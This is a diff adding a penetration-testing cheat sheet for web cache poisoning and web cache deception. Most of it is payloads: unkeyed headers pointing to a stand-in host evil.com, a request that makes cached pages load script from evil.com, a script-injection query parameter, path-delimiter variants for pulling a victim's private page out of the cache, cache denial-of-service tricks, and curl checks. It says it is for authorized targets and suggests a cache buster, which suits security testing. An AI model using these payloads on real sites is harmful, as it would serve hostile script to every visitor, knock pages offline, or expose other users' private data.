@@ -1,0 +1,79 @@
+# Web Cache Poisoning & Web Cache Deception
+# Two distinct bugs. Poisoning: inject into an UNKEYED input so the cache stores a
+# harmful response served to everyone. Deception: trick the cache into storing a
+# PRIVATE page so the next visitor reads someone else's data.
+# Authorized targets only. Burp "Param Miner" finds unkeyed inputs/cache buster.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# WEB CACHE POISONING
+# ══════════════════════════════════════════════════════════════════════════════
+# Method: add a cache buster (?cb=RANDOM) so you don't poison real users while
+# testing, find an UNKEYED header that changes the response, then confirm it's
+# cached (X-Cache: hit, Age:, repeat without the header).
+
+# ── Unkeyed headers to fuzz (reflected into the cached body?) ─────────────────
+X-Forwarded-Host: evil.com
+X-Host: evil.com
+X-Forwarded-Scheme: http
+X-Forwarded-Proto: http
+X-Forwarded-Server: evil.com
+X-Forwarded-For: evil.com
+X-Original-URL: /evil
+X-Rewrite-URL: /evil
+X-Forwarded-Port: 1337
+X-Forwarded-Prefix: /evil
+X-HTTP-Method-Override: POST
+Forwarded: host=evil.com
+# Param Miner wordlist covers dozens more (X-Oauth-, X-Timer, X-Wap-, etc.)
+
+# ── Classic impact: reflected X-Forwarded-Host into a script src / link ───────
+GET /?cb=1 HTTP/1.1
+Host: target.com
+X-Forwarded-Host: evil.com
+# If the cached page now loads  https://evil.com/resource.js  → stored XSS for all.
+
+# ── Fat GET / parameter cloaking (unkeyed query param) ────────────────────────
+GET /?cb=1&utm_content="><script>alert(1)</script> HTTP/1.1
+# Cache keys on path only, not the param → poisoned HTML cached.
+# Parameter cloaking: /?cb=1;utm=x   /?cb=1&callback=x   (cache & app parse differently)
+
+# ── Cache key normalization / delimiter differences ──────────────────────────
+# Cache treats these as the same key but origin treats them differently:
+/profile      vs  /profile?    vs  /profile#x
+/en/page      vs  /en//page    vs  /en/./page
+# Keyed-but-normalized headers: cache lowercases/strips a header the origin trusts.
+
+# ── DoS via poisoning (CPDoS) ─────────────────────────────────────────────────
+# Oversized header / bad method cached as an error page → cache serves the error:
+#   HTTP Method Override cached, X-Metachar-Injection, oversized header → 400 cached.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# WEB CACHE DECEPTION (serve a victim's private page from cache)
+# ══════════════════════════════════════════════════════════════════════════════
+# Append a static-looking suffix/delimiter so the cache stores the authenticated
+# response, then re-fetch WITHOUT the cookie.
+
+# ── Suffix / delimiter variants to try on an authenticated page ───────────────
+/account/profile/nonexistent.css
+/account/profile/nonexistent.js
+/account/profile.css
+/account/profile%00.css
+/account/profile%0a.css
+/account/profile;.css
+/account/profile%3Bfoo.css
+/account/profile/%2e%2e/static/x.css
+/account/profile?.css
+/account/profile#.css
+/account/profile/..%2fstatic%2fx.css
+# extensions caches commonly store: .css .js .png .jpg .gif .ico .svg .woff .txt .map
+
+# ── Confirm WCD ────────────────────────────────────────────────────────────────
+# curl -s "https://target/account/profile/x.css" -H "Cookie: $SESSION" -o a.html
+# curl -s "https://target/account/profile/x.css"                      -o b.html
+# diff a.html b.html  → identical private content served to the unauthenticated
+#   request = confirmed WCD (another user now reads your account page).
+
+# ── CONFIRM (both classes) ─────────────────────────────────────────────────────
+# Prove the cache serves the attacker-controlled / private response to a SECOND
+# request that lacks the trigger (X-Cache: hit, non-zero Age, clean repeat).
+# Report the unkeyed input + the stored impact, not just reflection.
